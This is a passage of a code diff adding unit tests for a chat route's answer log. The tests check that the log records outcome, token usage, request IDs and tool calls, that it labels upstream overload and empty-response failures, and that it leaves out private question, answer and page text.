+        { type: "response.output_text.delta", delta: "PRIVATE ANSWER TEXT" },
+        { type: "response.completed", response: { id: "resp_b", output: [], usage: { input_tokens: 1000, output_tokens: 20, output_tokens_details: { reasoning_tokens: 5 } } } },
+      ]));
+    mocks.runPageTool.mockResolvedValue({ content: "PRIVATE PAGE TEXT", label: "Read “Salary”" });
+    await post("gpt-6-luna");
+    const [line] = answerLog();
+    expect(line).toMatchObject({
+      evt: "chat.answer", sessionId: "session", provider: "openai", model: "gpt-6-luna", outcome: "completed", requests: 2, retries: 0,
+      usage: { input: 1900, cachedInput: 800, output: 50, reasoning: 5 }, requestIds: ["resp_a", "resp_b"],
+      toolCalls: [{ name: "read_note", ok: true, ms: expect.any(Number) }], delivered: true, proposals: 0,
+    });
+    expect(line.messageId).toBe(mocks.createMessage.mock.calls.at(-1)?.[0].data.id);
+    const written = JSON.stringify(line);
+    for (const secret of ["PRIVATE QUESTION TEXT", "PRIVATE ANSWER TEXT", "PRIVATE PAGE TEXT", "Salary", "SECRET-NOTE-ID-ARG"]) expect(written).not.toContain(secret);
+  });
+
+  it("names the failure category and logs it as an error", async () => {
+    mocks.fetch.mockResolvedValue(new Response(JSON.stringify({ type: "error", error: { type: "overloaded_error", message: "Overloaded" } }), { status: 529 }));
+    await post("claude-haiku-5-5");
+    const [line] = answerLog();
+    expect(line).toMatchObject({ outcome: "failed:busy", delivered: false, requests: 1, retries: 2 });
+    expect(errors.mock.calls.some(([text]) => String(text).includes('"evt":"chat.answer"'))).toBe(true);
+  });
+
+  it("tells a failure the route found itself apart from upstream failures", async () => {
+    mocks.fetch.mockResolvedValueOnce(sse([{ type: "response.completed", response: { output: [] } }]));
+    await post("gpt-6-luna");
+    expect(answerLog()[0]).toMatchObject({ outcome: "failed:empty" });
   });
 });
